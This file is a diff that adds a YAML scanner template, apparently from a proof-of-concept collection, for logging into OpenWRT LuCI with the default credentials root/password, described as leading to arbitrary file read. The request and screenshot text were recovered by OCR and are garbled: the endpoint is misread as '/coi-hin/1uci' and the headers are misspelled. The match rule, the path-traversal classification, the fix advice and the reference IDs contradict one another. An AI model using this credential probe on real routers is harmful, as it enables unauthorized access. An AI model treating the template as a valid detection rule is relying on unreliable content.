@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-20553'
+Name: 'OpenWRT 弱口令登录导致任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/coi-hin/1uci'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      luci_username=root&luci_password=password
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      luci_username=root&luci_password=password
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】OpenWRT 弱口令登录导致任意文件读取
+  【文章摘要】Fofa语法title=&quot;OpenWrt&quot;漏洞POCPOST /cgi-bin/luci HTTP/1.1Host: User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge...
+  【文章关键词】OpenWRT 弱口令登录导致任意文件读取
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743597797317086.png ---
+  Request
+  数据包扫描
+  美化
+  热加载
+  构造请求
+  Responses
+  0bytes / 439ms
+  美化
+  编码
+  POST-/coi-hin/1uci-HTTP/1.1
+  HTTP/1.1-302-Found
+  Host
+  Connection:-Keep-Alive
+  User-Aget. v-±oy.v (Windows-NT-10.0;-Win64; -x64)-ApplelebKit/537.36-(KHTML, -1ike-Gecko)-Chrome/131.0.0.0
+  m
+  Keep-Alive:-timeout=20
+  Safari/537.36
+  寸
+  set-c0okie:-sysauth_http=91fc6285f0640e1201889c8fef8a13d2;-path=/cgi-bin/1uci/;-SameSite=strict;-Http
+  Content-Type:-application/x-ww-form-urlencoded
+  location:-/cgi-bin/luci/
+  Content-Length
+  auto:-41
+  content-type:-text/html;-charset=UTF-8
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-40695）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=140695
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenWRT 弱口令登录导致任意文件读取
+    Description: |
+      【语料描述】OpenWRT 弱口令登录导致任意文件读取
+      【文章摘要】Fofa语法title=&quot;OpenWrt&quot;漏洞POCPOST /cgi-bin/luci HTTP/1.1Host: User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge...
+      【文章关键词】OpenWRT 弱口令登录导致任意文件读取
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743597797317086.png ---
+      Request
+      数据包扫描
+      美化
+      热加载
+      构造请求
+      Responses
+      0bytes / 439ms
+      美化
+      编码
+      POST-/coi-hin/1uci-HTTP/1.1
+      HTTP/1.1-302-Found
+      Host
+      Connection:-Keep-Alive
+      User-Aget. v-±oy.v (Windows-NT-10.0;-Win64; -x64)-ApplelebKit/537.36-(KHTML, -1ike-Gecko)-Chrome/131.0.0.0
+      m
+      Keep-Alive:-timeout=20
+      Safari/537.36
+      寸
+      set-c0okie:-sysauth_http=91fc6285f0640e1201889c8fef8a13d2;-path=/cgi-bin/1uci/;-SameSite=strict;-Http
+      Content-Type:-application/x-ww-form-urlencoded
+      location:-/cgi-bin/luci/
+      Content-Length
+      auto:-41
+      content-type:-text/html;-charset=UTF-8
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-40695）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-40695, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-40695). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
